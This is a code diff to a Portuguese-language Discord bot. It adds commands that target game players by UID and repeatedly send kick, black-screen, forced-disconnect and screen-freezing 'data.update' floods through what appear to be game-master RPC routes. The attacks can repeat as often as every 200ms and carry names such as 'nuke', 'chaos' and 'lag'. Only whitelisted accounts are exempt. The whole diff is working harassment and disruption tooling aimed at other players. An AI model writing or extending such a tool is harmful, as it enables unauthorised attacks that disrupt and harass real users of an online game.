@@ -567,7 +567,11 @@ async def kicktela(ctx, uid: str):
     await ctx.send(embed=embed)
 
 # ===================== HOLDS =====================
-async def _hold_task(ctx, uid, nome, duracao_s, intervalo_s, usar_tela=False):
+def ms_para_seg(ms: int) -> float:
+    """Converte milissegundos em segundos, com piso de 200ms."""
+    return max(0.2, float(ms) / 1000.0)
+
+async def _hold_task(ctx, uid, nome, duracao_s, intervalo_ms, usar_tela=False):
     inicio = time.monotonic()
     envios = 0
     cancelado = False
@@ -580,7 +584,7 @@ async def _hold_task(ctx, uid, nome, duracao_s, intervalo_s, usar_tela=False):
                 get_worker("/rpc/rota", {"rota": "data.capture", "alvo": uid, "corpo": 0}, timeout=20)
             get_worker("/rpc/kick", {"alvo": uid}, timeout=35)
             envios += 1
-            await asyncio.sleep(intervalo_s)
+            await asyncio.sleep(ms_para_seg(intervalo_ms))
     except asyncio.CancelledError:
         cancelado = True
         raise
@@ -592,11 +596,11 @@ async def _hold_task(ctx, uid, nome, duracao_s, intervalo_s, usar_tela=False):
             pass
 
 @bot.command(name="kickhold", help="Fica dando kick no jogador repetidamente até o tempo acabar")
-async def kickhold(ctx, uid: str, duracao: str, intervalo: int = 3):
+async def kickhold(ctx, uid: str, duracao: str, intervalo: int = 3000):
     try:
         uid = normalizar_uid(uid)
         seg = parse_duracao(duracao)
-        intervalo = max(2, min(int(intervalo), 20))
+        intervalo = max(200, min(int(intervalo), 60000))
     except ValueError as e:
         return await enviar_erro(ctx, e)
     if await verificar_protegido(ctx, uid):
@@ -606,17 +610,17 @@ async def kickhold(ctx, uid: str, duracao: str, intervalo: int = 3):
 
     nome = pegar_nome(uid)
     await ctx.send(
-        f"🔁 **KickHold** em **{nome}** (`{uid}`) por **{fmt_duracao(seg)}** (a cada {intervalo}s)\n"
-        f"Não para até o tempo acabar.\nPara cancelar: `!holdstop {uid}`"
+        f"🔁 **KickHold** em **{nome}** (`{uid}`) por **{fmt_duracao(seg)}** (a cada {intervalo}ms)\n"
+        f"Não para até o tempo acabar.\nPara cancelar: `!stop {uid}`"
     )
     HOLDS[uid] = asyncio.create_task(_hold_task(ctx, uid, nome, seg, intervalo, False))
 
 @bot.command(name="kicktelahold", help="Fica mandando tela preta + kick repetidamente até o tempo acabar")
-async def kicktelahold(ctx, uid: str, duracao: str, intervalo: int = 4):
+async def kicktelahold(ctx, uid: str, duracao: str, intervalo: int = 3000):
     try:
         uid = normalizar_uid(uid)
         seg = parse_duracao(duracao)
-        intervalo = max(2, min(int(intervalo), 20))
+        intervalo = max(200, min(int(intervalo), 60000))
     except ValueError as e:
         return await enviar_erro(ctx, e)
     if await verificar_protegido(ctx, uid):
@@ -626,8 +630,8 @@ async def kicktelahold(ctx, uid: str, duracao: str, intervalo: int = 4):
 
     nome = pegar_nome(uid)
     await ctx.send(
-        f"⬛👢 **KickTelaHold** em **{nome}** (`{uid}`) por **{fmt_duracao(seg)}** (a cada {intervalo}s)\n"
-        f"Para cancelar: `!holdstop {uid}`"
+        f"⬛👢 **KickTelaHold** em **{nome}** (`{uid}`) por **{fmt_duracao(seg)}** (a cada {intervalo}ms)\n"
+        f"Para cancelar: `!stop {uid}`"
     )
     HOLDS[uid] = asyncio.create_task(_hold_task(ctx, uid, nome, seg, intervalo, True))
 
@@ -646,6 +650,145 @@ async def holdstop(ctx, uid: str):
     task.cancel()
     HOLDS.pop(uid, None)
     await ctx.send(f"🛑 Hold cancelado → **{nome}**")
+
+# ===================== MOTOR DE COMBOS =====================
+# Cada combo é uma lista de rotas enviadas em sequência. "kick" usa o
+# /rpc/kick (que lê estado antes e depois); o resto vai por /rpc/rota.
+COMBOS = {
+    # nome curto -> (rotas em ordem, descrição)
+    "charge":  (["data.update", "data.update", "data.update", "gm.kick"], "3x data.update + kick"),
+    "carga":   (["data.update", "data.update", "data.update", "gm.kick"], "3x data.update + kick"),
+    "rec":     (["data.update", "gm.kick"], "1x data.update + kick"),
+    "cr":      (["data.update", "data.capture", "gm.kick"], "data.update + tela preta + kick"),
+    "chaos":   (["data.update", "data.capture", "data.update", "gm.kick"], "recarga + tela + recarga + kick"),
+    "full":    (["data.capture", "data.update", "gm.kick", "device_limit_kick"], "tela + recarga + kick + desconexão"),
+    "nuke":    (["data.capture", "data.update", "data.capture", "gm.kick", "device_limit_kick"], "combo máximo"),
+    "lag":     (["data.update"] * 5, "5x data.update seguidos (trava a tela)"),
+    "tela":    (["data.capture"], "tela preta só"),
+    "kick":    (["gm.kick"], "kick só"),
+    "dc":      (["device_limit_kick"], "desconecta o dispositivo"),
+    "mail":    (["mail.update", "data.update"], "recarrega correio + dados"),
+    "loja":    (["mapstore.update", "mapbag.update"], "recarrega loja e mochila"),
+}
+
+def executar_combo(uid: str, rotas: list) -> int:
+    """Roda uma sequência de rotas. Devolve quantas foram enviadas."""
+    n = 0
+    for rota in rotas:
+        if is_protegido(uid):
+            break
+        if rota in ("gm.kick", "kick"):
+            get_worker("/rpc/kick", {"alvo": uid}, timeout=35)
+        else:
+            get_worker("/rpc/rota", {"rota": rota, "alvo": uid, "corpo": 0}, timeout=25)
+        n += 1
+    return n
+
+async def _combo_loop(ctx, uid, nome, rotas, duracao_s, ms):
+    """Repete o combo até o tempo acabar, com intervalo em milissegundos."""
+    inicio = time.monotonic()
+    rodadas = 0
+    envios = 0
+    try:
+        while time.monotonic() - inicio < duracao_s:
+            if is_protegido(uid):
+                break
+            envios += executar_combo(uid, rotas)
+            rodadas += 1
+            await asyncio.sleep(ms_para_seg(ms))
+    except asyncio.CancelledError:
+        raise
+    finally:
+        HOLDS.pop(uid, None)
+        try:
+            await ctx.send(
+                f"✅ **Combo finalizado** → **{nome}** | "
+                f"Rodadas: {rodadas} | Envios: {envios}")
+        except Exception:
+            pass
+
+async def _iniciar_combo(ctx, uid, duracao, ms, nome_combo):
+    try:
+        uid = normalizar_uid(uid)
+        seg = parse_duracao(duracao)
+        ms = max(200, min(int(ms), 60000))
+    except ValueError as e:
+        return await enviar_erro(ctx, e)
+
+    if await verificar_protegido(ctx, uid):
+        return
+    if uid in HOLDS:
+        return await enviar_erro(ctx, f"Já existe algo ativo para `{uid}` — use `!stop {uid}`")
+
+    rotas, desc = COMBOS[nome_combo]
+    nome = pegar_nome(uid)
+    await ctx.send(
+        f"⚡ **{nome_combo}** → **{nome}** (`{uid}`)\n"
+        f"{desc}\n"
+        f"Duração: **{fmt_duracao(seg)}** | Intervalo: **{ms}ms**\n"
+        f"Para parar: `!stop {uid}`")
+    HOLDS[uid] = asyncio.create_task(
+        _combo_loop(ctx, uid, nome, rotas, seg, ms))
+
+@bot.command(name="charge", help="Combo: data.update x3 + kick, repetido. Ex: !charge <uid> <tempo> <ms>")
+async def charge(ctx, uid: str, duracao: str = "30s", ms: int = 500):
+    await _iniciar_combo(ctx, uid, duracao, ms, "charge")
+
+@bot.command(name="carga", help="Igual ao !charge")
+async def carga(ctx, uid: str, duracao: str = "30s", ms: int = 500):
+    await _iniciar_combo(ctx, uid, duracao, ms, "charge")
+
+@bot.command(name="cr", help="Combo curto: data.update + tela + kick")
+async def cr(ctx, uid: str, duracao: str = "30s", ms: int = 500):
+    await _iniciar_combo(ctx, uid, duracao, ms, "cr")
+
+@bot.command(name="chaos", help="Combo: recarga + tela + recarga + kick")
+async def chaos(ctx, uid: str, duracao: str = "30s", ms: int = 500):
+    await _iniciar_combo(ctx, uid, duracao, ms, "chaos")
+
+@bot.command(name="full", help="Combo: tela + recarga + kick + desconexão")
+async def full(ctx, uid: str, duracao: str = "30s", ms: int = 800):
+    await _iniciar_combo(ctx, uid, duracao, ms, "full")
+
+@bot.command(name="nuke", help="Combo máximo: tela+recarga+tela+kick+desconexão")
+async def nuke(ctx, uid: str, duracao: str = "30s", ms: int = 800):
+    await _iniciar_combo(ctx, uid, duracao, ms, "nuke")
+
+@bot.command(name="lag", help="Trava a tela: data.update repetido. Ex: !lag <uid> <tempo> <ms>")
+async def lag(ctx, uid: str, duracao: str = "20s", ms: int = 300):
+    await _iniciar_combo(ctx, uid, duracao, ms, "lag")
+
+@bot.command(name="stop", help="Para qualquer combo/hold ativo no jogador")
+async def stop(ctx, uid: str):
+    try:
+        uid = normalizar_uid(uid)
+    except ValueError as e:
+        return await enviar_erro(ctx, e)
+    task = HOLDS.get(uid)
+    if not task:
+        return await enviar_erro(ctx, f"Nada ativo para `{uid}`")
+    nome = pegar_nome(uid)
+    task.cancel()
+    HOLDS.pop(uid, None)
+    await ctx.send(f"🛑 Parado → **{nome}**")
+
+@bot.command(name="combos", help="Lista os combos disponíveis")
+async def combos(ctx):
+    embed = discord.Embed(
+        title="⚡ Combos",
+        description="Use `!<combo> <uid> <tempo> <ms>` — exemplo: `!charge 1116617097 30s 500`",
+        color=discord.Color.gold())
+    vistos = set()
+    for nome_combo, (rotas, desc) in COMBOS.items():
+        if desc in vistos:
+            continue
+        vistos.add(desc)
+        embed.add_field(
+            name=f"`!{nome_combo}`",
+            value=f"{desc}\n*{len(rotas)} rota(s) por rodada*",
+            inline=False)
+    embed.set_footer(text="Tempo: 30s, 5m, 1h | ms: milissegundos entre rodadas (mín 200)")
+    await ctx.send(embed=embed)
 
 # ===================== CLEARSERVES =====================
 @bot.command(name="clearserves", help="Kicka todos os donos de salas abertas (incluindo cloud). Respeita a whitelist.")
@@ -1093,6 +1236,39 @@ async def batch(ctx, *, uids: str):
         embed.description = "Nenhum dado retornado."
     await ctx.send(embed=embed)
 
+# ===================== ALIASES CURTOS =====================
+@bot.command(name="t", help="Atalho de !tela — tela preta (data.capture)")
+async def t_alias(ctx, uid: str):
+    await tela(ctx, uid)
+
+@bot.command(name="k", help="Atalho de !kick")
+async def k_alias(ctx, uid: str):
+    await kick(ctx, uid)
+
+@bot.command(name="kt", help="Atalho de !kicktela")
+async def kt_alias(ctx, uid: str):
+    await kicktela(ctx, uid)
+
+@bot.command(name="kh", help="Atalho de !kickhold — ex: !kh <uid> 30s 500")
+async def kh_alias(ctx, uid: str, duracao: str = "30s", intervalo: int = 3000):
+    await kickhold(ctx, uid, duracao, intervalo)
+
+@bot.command(name="th", help="Atalho de !kicktelahold — ex: !th <uid> 30s 500")
+async def th_alias(ctx, uid: str, duracao: str = "30s", intervalo: int = 3000):
+    await kicktelahold(ctx, uid, duracao, intervalo)
+
+@bot.command(name="s", help="Atalho de !stop")
+async def s_alias(ctx, uid: str):
+    await stop(ctx, uid)
+
+@bot.command(name="i", help="Atalho de !info")
+async def i_alias(ctx, uid: str, bruto: str = None):
+    await info(ctx, uid, bruto)
+
+@bot.command(name="si", help="Atalho de !statusinfo")
+async def si_alias(ctx, uid: str):
+    await statusinfo(ctx, uid)
+
 # ===================== HELP =====================
 @bot.command(name="help", help="Mostra todos os comandos do bot com descrição")
 async def help_cmd(ctx):
@@ -1130,6 +1306,35 @@ async def help_cmd(ctx):
             "`!func <rota> <uid> {json}` — Testa com payload próprio\n"
             "`!testar <uid>` — Testa TODAS as funções de uma vez\n"
             "Ex: `!func data.capture 1116617097`"
+        ),
+        inline=False
+    )
+    embed.add_field(
+        name="⚡ Combos (data.update + kick)",
+        value=(
+            "`!charge <uid> <tempo> <ms>` — 3x data.update + kick, repetido\n"
+            "`!cr <uid> <tempo> <ms>` — data.update + tela + kick\n"
+            "`!chaos <uid> <tempo> <ms>` — recarga + tela + recarga + kick\n"
+            "`!full <uid> <tempo> <ms>` — tela + recarga + kick + desconexão\n"
+            "`!nuke <uid> <tempo> <ms>` — combo máximo\n"
+            "`!lag <uid> <tempo> <ms>` — só data.update (trava a tela)\n"
+            "`!combos` — Lista todos os combos\n"
+            "`!stop <uid>` — Para qualquer combo/hold\n"
+            "Ex: `!charge 1116617097 30s 500`"
+        ),
+        inline=False
+    )
+    embed.add_field(
+        name="⌨️ Atalhos",
+        value=(
+            "`!t <uid>` — tela preta\n"
+            "`!k <uid>` — kick\n"
+            "`!kt <uid>` — kick + tela\n"
+            "`!kh <uid> <tempo> <ms>` — kick repetido\n"
+            "`!th <uid> <tempo> <ms>` — tela+kick repetido\n"
+            "`!i <uid>` — info do jogador\n"
+            "`!si <uid>` — statusinfo\n"
+            "`!s <uid>` — parar tudo"
         ),
         inline=False
     )
@@ -1174,7 +1379,7 @@ async def help_cmd(ctx):
         ),
         inline=False
     )
-    embed.set_footer(text="Durações: 30s, 5m, 1h, 2d | UIDs na whitelist não podem ser alvo de kick/tela")
+    embed.set_footer(text="Tempo: 30s, 5m, 1h | ms: milissegundos entre rodadas (mín 200) | whitelist protegida")
     await ctx.send(embed=embed)
 
 bot.run(DISCORD_TOKEN)
